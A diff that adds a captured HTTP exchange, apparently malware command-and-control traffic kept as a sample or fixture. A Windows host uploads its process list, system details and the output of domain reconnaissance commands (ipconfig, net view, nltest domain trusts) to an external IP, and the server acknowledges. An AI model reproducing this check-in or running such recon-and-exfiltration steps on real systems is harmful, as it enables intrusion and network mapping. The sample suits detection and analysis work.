@@ -1,0 +1,190 @@
+POST /del83/RIGSBY-WIN-PC_W617601.FA9325860BEDA50F635A6C71B33F8810/90 HTTP/1.1
+Content-Type: multipart/form-data; boundary=Arasfjasu7
+User-Agent: test
+Host: 200.29.24.36:8082
+Content-Length: 4591
+Cache-Control: no-cache
+
+--Arasfjasu7
+Content-Disposition: form-data; name="proclist"
+
+		***PROCESS LIST***
+
+[System Process]
+System
+smss.exe
+csrss.exe
+wininit.exe
+csrss.exe
+winlogon.exe
+services.exe
+lsass.exe
+lsm.exe
+svchost.exe
+svchost.exe
+svchost.exe
+svchost.exe
+svchost.exe
+svchost.exe
+svchost.exe
+spoolsv.exe
+svchost.exe
+svchost.exe
+svchost.exe
+taskhost.exe
+dwm.exe
+explorer.exe
+SearchIndexer.exe
+routedfiles.exe
+mscorsvw.exe
+mscorsvw.exe
+sppsvc.exe
+svchost.exe
+svchost.exe
+WmiPrvSE.exe
+svchost.exe
+taskeng.exe
+taskhost.exe
+svchost.exe
+
+
+--Arasfjasu7
+Content-Disposition: form-data; name="sysinfo"
+
+		***SYSTEMINFO***
+
+Host Name - RIGSBY-WIN-PC
+OS Name - Microsoft Windows 7 Professional 
+OS Version - Service Pack 1
+OS Architecture - 64-bit
+Product Type - Workstation
+Build Type - Multiprocessor Free
+Registered Owner - admin
+Registered Organization - 
+Serial Number - 45499-591-9152100-84143
+Install Date - 30/12/1899 00.00.00
+Last Boot Up Time - 30/12/1899 00.00.00
+Windows Directory - C:\Windows
+System Directory - C:\Windows\system32
+Boot Device - \Device\HarddiskVolume1
+
+Total Physical Memory - 8192 Mb
+Available Physical Memory - 8192 Mb
+
+
+		/c ipconfig /all
+
+Windows IP Configuration
+
+   Host Name . . . . . . . . . . . . : Rigsby-Win-PC
+   Primary Dns Suffix  . . . . . . . : pixelshine.net
+   Node Type . . . . . . . . . . . . : Hybrid
+   IP Routing Enabled. . . . . . . . : No
+   WINS Proxy Enabled. . . . . . . . : No
+   DNS Suffix Search List. . . . . . : pixelshine.net
+                                       localdomain
+
+Ethernet adapter Local Area Connection:
+
+   Connection-specific DNS Suffix  . : localdomain
+   Description . . . . . . . . . . . : Intel(R) PRO/1000 MT Network Connection
+   Physical Address. . . . . . . . . : 00-1F-CF-8B-32-9E
+   DHCP Enabled. . . . . . . . . . . : Yes
+   Autoconfiguration Enabled . . . . : Yes
+   IPv4 Address. . . . . . . . . . . : 10.1.75.167(Preferred) 
+   Subnet Mask . . . . . . . . . . . : 255.255.255.0
+   Lease Obtained. . . . . . . . . . : Monday, October 01, 2018 6:54:11 PM
+   Lease Expires . . . . . . . . . . : Tuesday, October 09, 2018 6:54:13 PM
+   Default Gateway . . . . . . . . . : 10.1.75.1
+   DHCP Server . . . . . . . . . . . : 10.1.75.4
+   DNS Servers . . . . . . . . . . . : 10.1.75.4
+   NetBIOS over Tcpip. . . . . . . . : Enabled
+
+Tunnel adapter isatap.localdomain:
+
+   Media State . . . . . . . . . . . : Media disconnected
+   Connection-specific DNS Suffix  . : 
+   Description . . . . . . . . . . . : Microsoft ISATAP Adapter
+   Physical Address. . . . . . . . . : 00-00-00-00-00-00-00-E0
+   DHCP Enabled. . . . . . . . . . . : No
+   Autoconfiguration Enabled . . . . : Yes
+
+
+		/c net config workstation
+Computer name                        \\RIGSBY-WIN-PC
+Full Computer name                   Rigsby-Win-PC.pixelshine.net
+User name                            judson.rigsby
+
+Workstation active on                
+	NetBT_Tcpip_{E82CB194-57D5-A9F4-810C-D36FBADC8459} (001FCF8B329E)
+
+Software version                     Windows 7 Professional
+
+Workstation domain                   PIXELSHINE
+Workstation Domain DNS Name          pixelshine.net
+Logon domain                         PIXELSHINE
+
+COM Open Timeout (sec)               0
+COM Send Count (byte)                16
+COM Send Timeout (msec)              250
+The command completed successfully.
+
+
+
+		/c net view /all
+System error 6118 has occurred.
+
+The list of servers for this workgroup is not currently available
+
+
+
+		/c net view /all /domain
+System error 6118 has occurred.
+
+The list of servers for this workgroup is not currently available
+
+
+
+		/c nltest /domain_trusts
+List of domain trusts:
+    0: PIXELSHINE pixelshine.net (NT 5) (Forest Tree Root) (Primary Domain) (Native)
+The command completed successfully
+
+
+		/c nltest /domain_trusts /all_trusts
+List of domain trusts:
+    0: PIXELSHINE pixelshine.net (NT 5) (Forest Tree Root) (Primary Domain) (Native)
+The command completed successfully
+
+
+		***LOCAL MACHINE DATA***
+
+User name: CN=Judson Rigsby,CN=Users,DC=pixelshine,DC=net
+Computer name: CN=RIGSBY-WIN-PC,CN=Computers,DC=pixelshine,DC=net
+Site name: Default-First-Site-Name
+Domain shortname: PIXELSHINE
+Domain name: pixelshine.net
+Forest name: pixelshine.net
+Domain controller: PixelShine-DC.pixelshine.net
+Forest trees:
+	1 pixelshine.net
+
+
+
+List of domains:
+PixelShine-DC.pixelshine.net
+Admin Name: Administrator
+Admin Name: Administrator
+Admin Name: Administrator
+
+
+--Arasfjasu7--
+
+
+HTTP/1.1 200 OK
+server: Cowboy
+date: Mon, 01 Oct 2018 19:01:33 GMT
+content-length: 3
+Content-Type: text/plain
+
+/1/
